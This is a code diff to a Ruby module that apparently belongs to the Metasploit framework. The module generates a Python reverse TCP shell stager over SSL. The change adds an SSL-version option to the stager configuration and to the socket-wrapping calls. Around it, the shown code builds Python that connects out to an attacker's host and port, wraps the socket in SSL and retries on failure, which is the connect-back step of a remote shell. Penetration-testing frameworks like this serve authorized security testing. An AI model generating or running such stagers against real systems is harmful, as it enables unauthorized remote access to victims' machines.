@@ -25,7 +25,8 @@ module Payload::Python::ReverseTcpSsl
       port:        datastore['LPORT'],
       host:        datastore['LHOST'],
       retry_count: datastore['StagerRetryCount'],
-      retry_wait:  datastore['StagerRetryWait']
+      retry_wait:  datastore['StagerRetryWait'],
+      ssl_version: datastore['SSLVersion']
     }
 
     generate_reverse_tcp_ssl(conf)
@@ -49,7 +50,7 @@ module Payload::Python::ReverseTcpSsl
     if opts[:retry_wait].blank? # do not retry at all (old style)
       cmd << "so=socket.socket(2,1)\n" # socket.AF_INET = 2
       cmd << "so.connect(('#{opts[:host]}',#{opts[:port]}))\n"
-      cmd << py_ssl_wrap_socket('so', 's')
+      cmd << py_ssl_wrap_socket('so', 's', '', opts[:ssl_version])
     else
       if opts[:retry_count] > 0
         cmd << "for x in range(#{opts[:retry_count].to_i}):\n"
@@ -59,7 +60,7 @@ module Payload::Python::ReverseTcpSsl
       cmd << "\ttry:\n"
       cmd << "\t\tso=socket.socket(2,1)\n" # socket.AF_INET = 2
       cmd << "\t\tso.connect(('#{opts[:host]}',#{opts[:port]}))\n"
-      cmd << py_ssl_wrap_socket('so', 's', "\t\t")
+      cmd << py_ssl_wrap_socket('so', 's', "\t\t", opts[:ssl_version])
       cmd << "\t\tbreak\n"
       cmd << "\texcept:\n"
       if opts[:retry_wait].to_i <= 0
